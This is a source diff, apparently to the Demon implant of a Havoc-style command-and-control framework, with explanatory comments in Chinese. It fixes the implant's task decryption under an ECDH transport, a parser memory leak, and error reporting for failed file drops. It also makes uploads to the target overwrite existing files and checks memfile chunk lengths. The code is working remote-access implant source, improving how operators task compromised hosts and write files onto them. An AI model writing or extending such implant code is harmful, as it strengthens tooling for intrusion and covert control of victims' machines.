@@ -141,9 +141,28 @@ VOID CommandDispatcher( VOID )
 
                 if ( CommandID != DEMON_COMMAND_NO_JOB ) {
                     PRINTF( "Task => RequestID:[%d : %x] CommandID:[%d : %x] TaskBuffer:[%x : %d]\n", RequestID, RequestID, CommandID, CommandID, TaskBuffer, TaskBufferSize )
+
+                    /* 释放上一个任务留下的解析器：一次响应里可能带多个任务，
+                     * 重复 ParserNew 会覆盖 Original 指针造成泄漏；零长度任务
+                     * 也会读到上一个任务的残留字节。 */
+                    ParserDestroy( &TaskParser );
+
                     if ( TaskBufferSize != 0 ) {
                         ParserNew( &TaskParser, TaskBuffer, TaskBufferSize );
-                        ParserDecrypt( &TaskParser, Instance->Config.AES.Key, Instance->Config.AES.IV );
+#ifdef ARCHON_ECDH_MODE
+                        /* ECDH 会话下服务端下发的是明文任务载荷：teamserver 的
+                         * dispatch::dispatcher_runtime::handle_get_job 对
+                         * is_ecdh_transport 的 agent 直接返回 job.payload
+                         * （见 teamserver/src/agents/crypto.rs 中同处注释），
+                         * 外层 AES-256-GCM 已经提供机密性。
+                         * 这里再按 AES-CTR 解一次会把 MemFile 头解成随机值，
+                         * 随后 NewMemFile() 用巨大的 ReadSize 做 MemCopy 崩溃。
+                         * 只有传统 AES-CTR 传输（ECDH 未激活）才需要解密。 */
+                        if ( ! Instance->ECDH.Active )
+#endif
+                        {
+                            ParserDecrypt( &TaskParser, Instance->Config.AES.Key, Instance->Config.AES.IV );
+                        }
                     }
 
                     for ( UINT32 FunctionCounter = 0 ;; FunctionCounter++ ) {
@@ -942,29 +961,41 @@ VOID CommandFS( PPARSER Parser )
             BOOL      Success   = TRUE;
             PVOID     Content   = NULL;
 
-            // TODO: handle error and communicate to the TS
+            if ( FileName == NULL || NameSize < sizeof( WCHAR ) )
+            {
+                PUTS( "FS::Upload: missing file name" )
+                PackageTransmitError( CALLBACK_ERROR_WIN32, ERROR_INVALID_PARAMETER );
+                Success = FALSE;
+                goto CleanupUpload;
+            }
 
             if ( MemFile && MemFile->IsCompleted )
             {
                 Content  = MemFile->Data;
-                FileSize = MemFile->Size;
+                FileSize = ( DWORD )MemFile->Size;
             }
             else if ( MemFile && ! MemFile->IsCompleted )
             {
+                /* 分块没到齐就落盘只会写出半截文件。回错误包让操作端的传输
+                 * 任务有明确结局，而不是永远等一个不会到的回执。 */
                 PRINTF( "MemFile [%x] was not completed\n", MemFileID );
+                PackageTransmitError( CALLBACK_ERROR_WIN32, ERROR_INVALID_DATA );
                 Success = FALSE;
                 goto CleanupUpload;
             }
             else
             {
                 PRINTF( "MemFile [%x] not found\n", MemFileID );
+                PackageTransmitError( CALLBACK_ERROR_WIN32, ERROR_FILE_NOT_FOUND );
                 Success = FALSE;
                 goto CleanupUpload;
             }
 
             PRINTF( "FileName[%d] => %ls\n", FileSize, FileName )
 
-            hFile = Instance->Win32.CreateFileW( FileName, GENERIC_WRITE, 0, NULL, CREATE_NEW, FILE_ATTRIBUTE_NORMAL, NULL );
+            /* CREATE_ALWAYS：同一路径重复上传时覆盖旧文件。
+             * 旧的 CREATE_NEW 会让第二次上传必然失败（ERROR_FILE_EXISTS）。 */
+            hFile = Instance->Win32.CreateFileW( FileName, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL );
             if ( ( ! hFile ) || ( hFile == INVALID_HANDLE_VALUE ) )
             {
                 PUTS( "CreateFileW: Failed" )
@@ -989,6 +1020,11 @@ VOID CommandFS( PPARSER Parser )
                 SysNtClose( hFile );
                 hFile = NULL;
             }
+
+            /* 无论成功与否都释放 MemFile：上传任务到此结束，留着只会让每次
+             * 上传永久占用一份与文件同大小的堆内存。 */
+            if ( MemFile != NULL )
+                RemoveMemFile( MemFileID );
 
             if ( ! Success ) {
                 goto CLEAR_LEAVE;
@@ -3316,6 +3352,17 @@ VOID CommandMemFile( PPARSER Parser )
     Data.Buffer = ParserGetBytes( Parser, &Data.Length );
 
     // TODO: handle out of order packets?
+
+    /* 解析失败（长度字段越界）或分块长度超过声明的总长时直接回失败，
+     * 不进入 ProcessMemFileChunk，避免用无效长度写堆。 */
+    if ( Data.Buffer == NULL || ( SIZE_T )Data.Length > Size ) {
+        PRINTF( "Invalid MemFile chunk: id=%x size=%llx len=%u data=%p\n",
+                ID, ( UINT64 )Size, Data.Length, Data.Buffer );
+        PackageAddInt32( Package, ID );
+        PackageAddInt32( Package, FALSE );
+        PackageTransmit( Package );
+        return;
+    }
 
     MemFile = ProcessMemFileChunk( ID, Size, Data.Buffer, Data.Length );
 
